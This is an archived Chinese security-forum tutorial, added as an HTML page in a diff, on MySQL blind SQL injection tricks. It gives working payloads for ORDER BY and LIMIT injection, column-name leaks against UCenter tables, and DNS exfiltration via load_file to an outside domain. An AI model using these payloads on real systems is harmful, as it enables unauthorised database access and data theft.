@@ -1,0 +1,190 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Mysql 另类盲注中的一些技巧</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Mysql 另类盲注中的一些技巧</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-04-19 18:28:34
+
+<br>
+
+浏览：3465
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Mysql 另类盲注中的一些技巧</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-04-19 18:28:34</span>
+<span class="meta_comments"><a href="articles-1344.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3465</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">----------------------------------------------------------------------------<br>
+<br>
+# oldjun注：帮朋友打下广告，新书上市。<br>
+<br>
+官方连接：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fhi.baidu.com%2F%25D3%25C7%25D3%25F4%25B5%25C4%25BA%25DA%25D3%25A5%2Fblog%2Fitem%2Fc46335d2f291df0c3bf3cf07.html" target="_blank">http://hi.baidu.com/%D3%C7%D3%F4%B5%C4%BA%DA%D3%A5/blog/item/c46335d2f291df0c3bf3cf07.html</a><br>
+<br>
+书名：《黑客攻击实战入门》 作者：BlAck.Eagle &amp;&amp;冰Sugar<br>
+<br>
+----------------------------------------------------------------------------<br>
+<br>
+很多技巧从国外的paper学到的，不过国内没有多少人使用，所以发出来，笔记下~<br>
+<br>
+<strong>一、order by 的参数注入技巧：</strong><br>
+两种方法，思路都一样。<br>
+<br>
+example. “select username,password from uc_members order by”.$_GET['oderby']<br>
+<br>
+a.常见的利用方法：<br>
+1.[SQL]<div id="code0"><pre><code class="sql">select username,password from uc_members order by 1,If((select 1)=2,1,(select value from uc_settings));</code></pre></div>返回错误：<div class="quote"><blockquote>[Err] 1242 - Subquery returns more than 1 row</blockquote></div><br>
+2.[SQL]<div id="code1"><pre><code class="sql">select username,password from uc_members order by 1,If((select 1)=1,1,(select value from uc_settings));</code></pre></div>返回正常。<br>
+<br>
+b.国外paper看到的方法：<br>
+1.[SQL]<div id="code2"><pre><code class="sql">select username,password from uc_members order by 1,(select case when(2&lt;1) then 1 else 1*(select username from uc_members)end)=1;</code></pre></div>返回错误：<div class="quote"><blockquote>[Err] 1242 - Subquery returns more than 1 row</blockquote></div><br>
+2.[SQL]<div id="code3"><pre><code class="sql">select username,password from uc_members order by 1,(select case when(2&gt;1) then 1 else 1*(select username from uc_members)end)=1;</code></pre></div>返回正常。<br>
+<br>
+<strong>二、limit 的参数注入技巧：</strong><br>
+<br>
+a.order by之后的limit参数 的注入，因为正常的sql语句order by后无法接union，所以没有好办法，就一个鸡肋思路：into outfile '/www/root/xxx.php';<br>
+<br>
+b.limit前无order by时的注入，那就方便多了，后面可以直接接union select ，随便怎么注都行了：<div id="code4"><pre><code class="php">select * from cdb_members&nbsp;&nbsp;limit 1 union select 1,2,3,4,5,6,7,8,9,10,1,2,3,4,5,6,7,8,9,10,1,2,3,4,5,6,7,8,9,10,1,2,3,4,5,6,7,8,9,10,1,2,3,4,5,6,7</code></pre></div>这里还有个技巧，使用procedure analyse可以获取字段名称：<div id="code5"><pre><code class="php">select * from cdb_members where uid=1 limit 1,1 procedure analyse()</code></pre></div>不过procedure analyse同样不能使用在order by之后：<br>
+[SQL]<div id="code6"><pre><code class="sql">select * from cdb_members order by uid desc limit 1 procedure analyse()</code></pre></div><div class="quote"><blockquote>[Err] 1386 - Can't use ORDER clause with this procedure</blockquote></div><br>
+
+<br>
+<strong>三、无法猜测字段时的技巧：</strong><br>
+<br>
+在mysql5以下版本或者information_schema 无法访问的时候，无法猜到某个表的字段名，于是可以采用这个办法，在子查询中使用%0，报错获得列名。以ucenter的uc_members为例。<br>
+<br>
+1.猜测列数：<div id="code7"><pre><code class="sql">SELECT 1 FROM `uc_members` where (SELECT * FROM `uc_members`)=(1)</code></pre></div>返回错误：<div class="quote"><blockquote>#1241 - Operand should contain 12 column(s)</blockquote></div><br>
+2.<div id="code8"><pre><code class="sql">SELECT 1 FROM `uc_members` where (1,2,3,4,5,6,7,8,9,10,11,12)=(SELECT * FROM `uc_members` union select 1,2,3,4,5,6,7,8,9,10,11,12 limit 1)</code></pre></div>返回正常。<br>
+3.<div id="code9"><pre><code class="sql">SELECT 1 FROM `uc_members` where (1,2,3,4,5,6,7,8,9,10,11,12)=(SELECT * FROM `uc_members` union select 1%0,2,3,4,5,6,7,8,9,10,11,12 limit 1)</code></pre></div>返回错误：<div class="quote"><blockquote>#1048 - Column 'uid' cannot be null</blockquote></div><br>
+4.<div id="code10"><pre><code class="sql">SELECT 1 FROM `uc_members` where (1,2,3,4,5,6,7,8,9,10,11,12)=(SELECT * FROM `uc_members` union select 1,2%0,3,4,5,6,7,8,9,10,11,12 limit 1)</code></pre></div>返回错误：<div class="quote"><blockquote>#1048 - Column 'username' cannot be null</blockquote></div><br>
+5. ……<br>
+<br>
+注：5.1以上版本不适用，字段必须为非空（not null）<br>
+<br>
+<strong>四、windows下利用dns解析盲注的技巧：</strong><br>
+<br>
+如果盲注很累，或者页面无论and 1=1还是and 1=2的时候返回都一模一样，这个时候利用dns进行注入是个不错的方法，前提是win环境root权限下的mysql，利用load_file函数读取远程文件的思路。本地搭建一个dns服务器，然后将特定域名的NS server转过来。然后进行注入，并抓包。<br>
+<br>
+本地测试了下（实际注入中单引号可以编码）：<div id="code11"><pre><code class="sql">select load_file(concat('\\\\aaa1.',(select user()),'.oldjun.com\\a.txt'))</code></pre></div>，抓包成功获得select的结果：<br>
+<br>
+<div class="quote"><blockquote>29&nbsp; &nbsp; &nbsp; &nbsp; 28.524843&nbsp; &nbsp; &nbsp; &nbsp; 192.168.9.107&nbsp; &nbsp; &nbsp; &nbsp; 192.168.1.2&nbsp; &nbsp; &nbsp; &nbsp; DNS&nbsp; &nbsp; &nbsp; &nbsp; Standard query A <a href="/cdn-cgi/l/email-protection#c8a9a9a9f9e6baa7a7bc88a4a7aba9a4a0a7bbbce6a7a4aca2bda6e6aba7a5"><span class="__cf_email__" data-cfemail="7f1e1e1e4e510d10100b3f13101c1e1317100c0b5110131b150a11511c1012">[email&nbsp;protected]</span></a></blockquote></div><br>
+
+<br>
+如图所示：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1705/17051210228c30e688a306d289.jpeg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1705/17051210228c30e688a306d289.jpeg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
